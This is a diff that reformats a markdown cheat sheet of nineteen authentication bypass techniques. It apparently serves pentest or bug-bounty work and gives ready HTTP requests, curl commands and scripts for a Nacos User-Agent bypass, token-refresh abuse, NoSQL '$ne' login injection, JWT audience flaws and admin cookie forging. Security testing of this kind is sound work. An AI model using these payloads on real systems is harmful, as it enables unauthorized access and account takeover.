@@ -1,12 +1,16 @@
 # Miscellaneous Authentication Bypass Techniques
 
-Collection of unusual and logic-based authentication bypass techniques that automated scanners typically miss. Each exploits distinct class of backend flaw: missing field enforcement, header-based bypass, type confusion, protocol-level auth sharing, and cookie structure reverse-engineering.
+Collection of unusual and logic-based authentication bypass techniques that
+automated scanners typically miss. Each exploits distinct class of backend flaw:
+missing field enforcement, header-based bypass, type confusion, protocol-level
+auth sharing, and cookie structure reverse-engineering.
 
 ---
 
 ## 1. Nacos User-Agent Header Authentication Bypass
 
-Nacos trusts `User-Agent: Nacos-Server` header as authentication signal, bypassing access controls entirely.
+Nacos trusts `User-Agent: Nacos-Server` header as authentication signal,
+bypassing access controls entirely.
 
 ```http
 GET /nacos/v1/auth/users?pageNo=1&pageSize=9&search=accurate HTTP/1.1
@@ -16,7 +20,9 @@ User-Agent: Nacos-Server
 
 No credentials required. Request processed as internal Nacos service.
 
-**Impact:** Full access to Nacos dashboard, service registry (all internal microservice addresses/ports), configuration files (DB credentials, API keys), ability to modify service configurations in production.
+**Impact:** Full access to Nacos dashboard, service registry (all internal
+microservice addresses/ports), configuration files (DB credentials, API keys),
+ability to modify service configurations in production.
 
 **Testing:**
 
@@ -28,7 +34,9 @@ No credentials required. Request processed as internal Nacos service.
 
 ## 2. Refresh Token Endpoint Missing Authorization Check
 
-Token refresh endpoints accepting `username` parameter in body may not enforce `Authorization` header — removing it allows generating valid tokens for arbitrary users.
+Token refresh endpoints accepting `username` parameter in body may not enforce
+`Authorization` header — removing it allows generating valid tokens for
+arbitrary users.
 
 ```http
 POST /refresh/tokenlogin HTTP/1.1
@@ -38,7 +46,8 @@ Content-Type: application/json
 {"username": "victim@example.com"}
 ```
 
-No `Authorization: Bearer <token>` header sent. Server returns valid Bearer token for specified username.
+No `Authorization: Bearer <token>` header sent. Server returns valid Bearer
+token for specified username.
 
 ```bash
 curl -s -X POST https://target.example.com/refresh/tokenlogin \
@@ -46,13 +55,15 @@ curl -s -X POST https://target.example.com/refresh/tokenlogin \
   -d '{"username":"victim@example.com"}'
 ```
 
-**Common paths:** `/refresh`, `/token/refresh`, `/api/auth/refresh`, `/refresh/tokenlogin`
+**Common paths:** `/refresh`, `/token/refresh`, `/api/auth/refresh`,
+`/refresh/tokenlogin`
 
 ---
 
 ## 3. JSON NoSQL Injection in Login (`{"$ne": null}`)
 
-Login endpoints accepting JSON bodies + passing credentials directly to NoSQL query (MongoDB) may be injectable if special operators unsanitized.
+Login endpoints accepting JSON bodies + passing credentials directly to NoSQL
+query (MongoDB) may be injectable if special operators unsanitized.
 
 ```http
 POST /api/login HTTP/1.1
@@ -74,7 +85,9 @@ Content-Type: application/json
 
 ## 4. HTTP Method Override to Bypass Endpoint Authorization
 
-Some endpoints enforce authorization differently depending on HTTP method. Overriding method via header or query parameter can reach protected functionality.
+Some endpoints enforce authorization differently depending on HTTP method.
+Overriding method via header or query parameter can reach protected
+functionality.
 
 ```http
 POST /admin/disable-2fa HTTP/1.1
@@ -97,7 +110,8 @@ GET /admin/disable-2fa?_method=POST HTTP/1.1
 
 ## 5. Liferay Portlet Direct Access via `p_p_id` Parameter
 
-Liferay CMS exposes portlets via `p_p_id` URL parameter. Numeric portlet IDs can be iterated to access portlets not linked from login page.
+Liferay CMS exposes portlets via `p_p_id` URL parameter. Numeric portlet IDs can
+be iterated to access portlets not linked from login page.
 
 ```
 https://target.example.com/web/guest/home?p_p_id=58
@@ -120,7 +134,9 @@ done
 
 ## 6. JWT Missing Audience (`aud`) Validation — Any Microsoft-Signed Token Accepted
 
-Apps using Microsoft SSO for JWT validation may only verify token signature, not `aud` (audience) claim. Any valid Microsoft-issued JWT — including example tokens from Microsoft's documentation — is accepted.
+Apps using Microsoft SSO for JWT validation may only verify token signature, not
+`aud` (audience) claim. Any valid Microsoft-issued JWT — including example
+tokens from Microsoft's documentation — is accepted.
 
 ```http
 GET /internal/api/endpoint HTTP/1.1
@@ -138,7 +154,9 @@ echo "eyJ..." | cut -d. -f2 | base64 -d | python3 -m json.tool | grep -E '"aud"|
 
 ## 7. XML Authentication Type Attribute Set to Null/Zero
 
-Apps using XML-based authentication w/ `type` attribute on credential field may bypass password verification when `type` is set to `0` (null) w/ empty credential value.
+Apps using XML-based authentication w/ `type` attribute on credential field may
+bypass password verification when `type` is set to `0` (null) w/ empty
+credential value.
 
 **Original (base64-decoded):**
 
@@ -158,13 +176,16 @@ Apps using XML-based authentication w/ `type` attribute on credential field may 
 </request>
 ```
 
-Re-encode to base64 and send as request body. Also test `type="null"`, `type=""`, and removal of `type` attribute entirely.
+Re-encode to base64 and send as request body. Also test `type="null"`,
+`type=""`, and removal of `type` attribute entirely.
 
 ---
 
 ## 8. HTTP Response Code 302 → 200 Manipulation (Response Body Leak)
 
-When server renders full authenticated page in response body before issuing 302 redirect, changing status code to 200 bypasses redirect-based authentication gate.
+When server renders full authenticated page in response body before issuing 302
+redirect, changing status code to 200 bypasses redirect-based authentication
+gate.
 
 **Caido Match & Replace Rules:**
 
@@ -188,7 +209,9 @@ curl -s -o response.html -w "%{http_code} %{size_download}" https://target.examp
 
 ## 9. Unverified Email Change — Session Bound to Mutable Email
 
-When sessions are keyed to email address rather than immutable user ID, and email changes require no ownership verification, attacker can pre-claim victim's email and inherit their session.
+When sessions are keyed to email address rather than immutable user ID, and
+email changes require no ownership verification, attacker can pre-claim victim's
+email and inherit their session.
 
 **Attack flow:**
 
@@ -209,20 +232,28 @@ When sessions are keyed to email address rather than immutable user ID, and emai
 
 ## 10. HTTP/2 Multiplexed Connection Auth Context Sharing (NTLM/Negotiate)
 
-libcurl stores NTLM/Negotiate auth state on shared connection object (`connectdata`) rather than per-stream. With HTTP/2 multiplexing, multiple Easy Handles share one connection — unauthenticated stream can inherit auth context of authenticated stream.
+libcurl stores NTLM/Negotiate auth state on shared connection object
+(`connectdata`) rather than per-stream. With HTTP/2 multiplexing, multiple Easy
+Handles share one connection — unauthenticated stream can inherit auth context
+of authenticated stream.
 
 - `conn->ntlm` and `conn->negotiate` structs attached to `connectdata`
 - HTTP/2: N streams per connection, all share same auth state
 - When Handle A authenticates, `conn->ntlm.state = AUTHENTICATED`
-- Handle B added to same multi handle inherits state + receives 200 OK w/o credentials
+- Handle B added to same multi handle inherits state + receives 200 OK w/o
+  credentials
 
-**Relevance:** Applications using libcurl multi interface w/ HTTP/2 and NTLM/Negotiate; proxy/middleware pooling HTTP/2 connections across users; microservice architectures w/ shared HTTP clients.
+**Relevance:** Applications using libcurl multi interface w/ HTTP/2 and
+NTLM/Negotiate; proxy/middleware pooling HTTP/2 connections across users;
+microservice architectures w/ shared HTTP clients.
 
 ---
 
 ## 11. Rails UJS `data-method="post"` Gadget for CSRF-Style OAuth Linking
 
-Rails applications w/ UJS treat anchor tags w/ `data-method="post"` as POST requests. In pre-verification account flows, attacker can inject such link to trigger OAuth account linking POST without form.
+Rails applications w/ UJS treat anchor tags w/ `data-method="post"` as POST
+requests. In pre-verification account flows, attacker can inject such link to
+trigger OAuth account linking POST without form.
 
 ```html
 <a href="/accounts/{victim_account_id}/external-login/1" data-method="post">Connect to Google</a>
@@ -240,7 +271,8 @@ Rails applications w/ UJS treat anchor tags w/ `data-method="post"` as POST requ
 
 ## 12. Invite Key / Token Exposed in API Response Body
 
-Invite management APIs returning full invite URLs or raw invite tokens to sender allow bypassing email verification for invited users.
+Invite management APIs returning full invite URLs or raw invite tokens to sender
+allow bypassing email verification for invited users.
 
 ```http
 GET /rest/v1.1/sites/{siteId}/invites?http_envelope=1&status=all&number=100 HTTP/1.1
@@ -248,7 +280,8 @@ Host: target.example.com
 Authorization: Bearer <inviter_token>
 ```
 
-Response includes `invite_key` or full invite URLs for all pending invitations. Use link to register w/o email access.
+Response includes `invite_key` or full invite URLs for all pending invitations.
+Use link to register w/o email access.
 
 ---
 
@@ -261,7 +294,8 @@ Authorization enforced purely client-side via hidden form fields.
 document.forms[0].scSelCen.value = "admin"
 ```
 
-**Common hidden field names:** `scSelCen`, `role`, `access_level`, `user_type`, `privilege`, `group`, `isAdmin`
+**Common hidden field names:** `scSelCen`, `role`, `access_level`, `user_type`,
+`privilege`, `group`, `isAdmin`
 
 **Testing:**
 
@@ -273,7 +307,9 @@ document.forms[0].scSelCen.value = "admin"
 
 ## 14. ASP.NET ViewState Enumeration — Hidden State in Form Submissions
 
-ASP.NET WebForms carry stateful hidden fields (`__VIEWSTATE`, `__VIEWSTATEGENERATOR`, `__EVENTVALIDATION`) that must be harvested from each response before POST submissions.
+ASP.NET WebForms carry stateful hidden fields (`__VIEWSTATE`,
+`__VIEWSTATEGENERATOR`, `__EVENTVALIDATION`) that must be harvested from each
+response before POST submissions.
 
 ```python
 import requests
@@ -294,31 +330,40 @@ data = {
 resp = session.post("https://target.example.com/PKI/PassReset.aspx", data=data, verify=False)
 ```
 
-**Notes:** Extract ViewState before every POST (values change per response); use distinct error messages as enumeration oracles.
+**Notes:** Extract ViewState before every POST (values change per response); use
+distinct error messages as enumeration oracles.
 
 ---
 
 ## 15. Email Bot Auto-Click Verification Bypass
 
-Enterprise email security gateways (Proofpoint, Mimecast, Symantec, Microsoft Defender Safe Links) automatically fetch all URLs in incoming emails. If email verification triggered by bare HTTP GET, security bot verifies email w/o human action.
+Enterprise email security gateways (Proofpoint, Mimecast, Symantec, Microsoft
+Defender Safe Links) automatically fetch all URLs in incoming emails. If email
+verification triggered by bare HTTP GET, security bot verifies email w/o human
+action.
 
 **Attack flow:**
 
 1. Register account w/ attacker's email
-2. Change account email to corporate address at organization known to use link-scanning bots
+2. Change account email to corporate address at organization known to use
+   link-scanning bots
 3. Verification email sent to corporate address
 4. Organization's scanning bot fetches verification URL
 5. Platform marks corporate email as verified — no real owner action required
 
-**Detection:** Verification event immediately follows email delivery (seconds); non-human User-Agent in verification request.
+**Detection:** Verification event immediately follows email delivery (seconds);
+non-human User-Agent in verification request.
 
-**Remediation:** Require secondary action after page load (CSRF token via POST); gate verification on rendered page click, not URL fetch.
+**Remediation:** Require secondary action after page load (CSRF token via POST);
+gate verification on rendered page click, not URL fetch.
 
 ---
 
 ## 16. Cookie Encoding Reverse-Engineering → Admin Cookie Crafting (UTF-16LE)
 
-Session cookies embedding username in simple, reversible encoding (e.g., UTF-16LE) w/o cryptographic integrity protection can be reverse-engineered by creating multiple test accounts and comparing cookie bytes.
+Session cookies embedding username in simple, reversible encoding (e.g.,
+UTF-16LE) w/o cryptographic integrity protection can be reverse-engineered by
+creating multiple test accounts and comparing cookie bytes.
 
 **Step 1: Compare cookies across accounts:**
 
@@ -334,7 +379,8 @@ a = 6100,  d = 6400,  i = 6900,  m = 6D00,  n = 6E00
 t = 7400,  e = 6500,  s = 7300,  1 = 3100,  2 = 3200
 ```
 
-Cookie structure: `[2-byte prefix][~16-byte session][1-byte length][encoded username][4-byte suffix]`
+Cookie structure: `[2-byte prefix][~16-byte session][1-byte length][encoded
+username][4-byte suffix]`
 
 **Step 3: Construct Admin Cookie:**
 
@@ -353,13 +399,15 @@ Crafted cookie:
 # 0102 vs 0100 may indicate role/privilege flag byte
 ```
 
-**Key indicators:** Cookie length scales w/ username length; `.NET` applications (`X-Powered-By: ASP.NET`).
+**Key indicators:** Cookie length scales w/ username length; `.NET` applications
+(`X-Powered-By: ASP.NET`).
 
 ---
 
 ## 17. Empty / Null / Omitted Field Authentication Bypass
 
-Multi-field authentication forms (email + name, email + phone, email + company) may bypass secondary field validation when submitted as empty, null, or omitted.
+Multi-field authentication forms (email + name, email + phone, email + company)
+may bypass secondary field validation when submitted as empty, null, or omitted.
 
 ```http
 # Bypass Variant 1 — Empty String
@@ -392,7 +440,10 @@ if (!name || user.name == name) { grantAccess(); }  // empty string bypass
 
 ## 18. Bot Authentication Nil-Match User Impersonation
 
-Auth systems parsing composite keys by splitting on delimiter (e.g., `-`) produce `nil`/`null` for empty segments. If regular user accounts share same default `nil` value for token field, nil-match query authenticates as those users.
+Auth systems parsing composite keys by splitting on delimiter (e.g., `-`)
+produce `nil`/`null` for empty segments. If regular user accounts share same
+default `nil` value for token field, nil-match query authenticates as those
+users.
 
 ```ruby
 def authenticate_bot(bot_key)
@@ -408,7 +459,10 @@ Test: `{user_id}-`, `{id}-null`, `{id}-undefined`, `{id}-0`
 
 ## 19. Signup Email Substitution — Provisioning Endpoint Bypass
 
-When signup flow uses separate backend provisioning endpoint from initial form, and provisioning endpoint doesn't re-validate email ownership, changing `EmailAddress` parameter in provisioning request creates account under any email.
+When signup flow uses separate backend provisioning endpoint from initial form,
+and provisioning endpoint doesn't re-validate email ownership, changing
+`EmailAddress` parameter in provisioning request creates account under any
+email.
 
 ```http
 POST /signup/provisionuser HTTP/1.1
